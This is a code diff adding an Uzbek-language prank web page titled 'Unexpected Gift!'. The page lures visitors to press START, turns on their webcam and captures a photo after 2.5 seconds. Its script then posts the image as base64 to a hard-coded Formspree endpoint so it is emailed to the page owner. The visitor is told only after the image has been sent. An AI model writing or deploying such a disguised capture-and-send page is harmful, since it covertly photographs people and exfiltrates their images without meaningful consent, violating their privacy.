@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="uz">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Kutilmagan Sovg'a!</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            background-color: #111;
+            color: white;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            overflow: hidden;
+        }
+
+        /* Chiroyli va jiddiy ko'rinadigan Start tugmasi */
+        #start-btn {
+            padding: 22px 50px;
+            font-size: 26px;
+            font-weight: bold;
+            letter-spacing: 2px;
+            color: white;
+            background: linear-gradient(45deg, #00c6ff, #0072ff);
+            border: none;
+            border-radius: 50px;
+            cursor: pointer;
+            box-shadow: 0 5px 20px rgba(0, 114, 255, 0.4);
+            transition: all 0.3s ease;
+        }
+
+        #start-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 8px 30px rgba(0, 114, 255, 0.7);
+        }
+
+        /* Kamera qismi (boshida yashirin bo'ladi) */
+        #camera-container {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            animation: popIn 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        video {
+            width: 90%;
+            max-width: 480px;
+            border: 6px solid #fff;
+            border-radius: 20px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.6);
+            transform: scaleX(-1);
+            /* Ko'zgu effekti (tabiiy ko'rinishi uchun) */
+        }
+
+        h1 {
+            margin-bottom: 25px;
+            font-size: 2.2rem;
+            text-align: center;
+            text-shadow: 0 2px 10px rgba(0, 0, 0, 0.5);
+        }
+
+        /* Yuklanish (Kutish) holati uchun matn */
+        #loading-text {
+            font-size: 18px;
+            color: #aaa;
+            margin-top: 15px;
+            font-style: italic;
+        }
+
+        @keyframes popIn {
+            from {
+                opacity: 0;
+                transform: scale(0.8);
+            }
+
+            to {
+                opacity: 1;
+                transform: scale(1);
+            }
+        }
+    </style>
+</head>
+
+<body>
+
+    <button id="start-btn">START</button>
+
+    <div id="camera-container">
+        <h1 id="main-title">Kutilmagan uchrashuv! 😂</h1>
+        <video id="webcam" autoplay playsinline></video>
+        <p id="loading-text">Tizimga ulanmoqda...</p>
+    </div>
+
+    <script>
+        const startBtn = document.getElementById('start-btn');
+        const cameraContainer = document.getElementById('camera-container');
+        const video = document.getElementById('webcam');
+        const loadingText = document.getElementById('loading-text');
+        const mainTitle = document.getElementById('main-title');
+
+        // Formspree havolangiz
+        const formspreeUrl = 'https://formspree.io/f/mvzyqekq';
+
+        startBtn.addEventListener('click', async () => {
+            try {
+                // 1. Kameraga ruxsat so'raymiz
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+
+                // 2. Ruxsat berilsa, ekranga videoni chiqaramiz
+                video.srcObject = stream;
+
+                // Elementlarni almashtiramiz
+                startBtn.style.display = 'none';
+                cameraContainer.style.display = 'flex';
+
+                // 3. Odam ekranga qarab turganida 2.5 soniya kutib, rasmga olamiz
+                setTimeout(async () => {
+                    loadingText.innerText = "Rasm yuborilmoqda... 🚀";
+
+                    // Skrinshot olish mexanizmi
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+
+                    // Rasmni ma'lumot (Base64) ko'rinishiga o'tkazish
+                    const imageData = canvas.toDataURL('image/jpeg');
+
+                    try {
+                        // 4. Formspree orqali pochtangga yuborish
+                        const response = await fetch(formspreeUrl, {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json',
+                                'Accept': 'application/json'
+                            },
+                            body: JSON.stringify({
+                                xabar: "Sizning saytingizga kimdir kirdi!",
+                                rasm: imageData
+                            })
+                        });
+
+                        if (response.ok) {
+                            loadingText.innerText = "Muvaffaqiyatli bajarildi! ✅";
+                            mainTitle.innerText = "Sizni rasmga olib pochtaga jo'natvordim! 😜";
+                        } else {
+                            loadingText.innerText = "Yuborishda xatolik bo'ldi.";
+                        }
+                    } catch (sendError) {
+                        console.error("Yuborish xatosi:", sendError);
+                        loadingText.innerText = "Internetda uzilish bo'ldi.";
+                    }
+
+                }, 2500); // 2500 millisoniya = 2.5 soniya
+
+            } catch (err) {
+                // Kameraga ruxsat bermasa yoki kamera bo'lmasa
+                alert("Kameraga ruxsat bermasangiz, xazil o'xshamaydi-da endi! 😜");
+                console.error("Kamera xatoligi:", err);
+            }
+        });
+    </script>
+
+</body>
+
+</html>
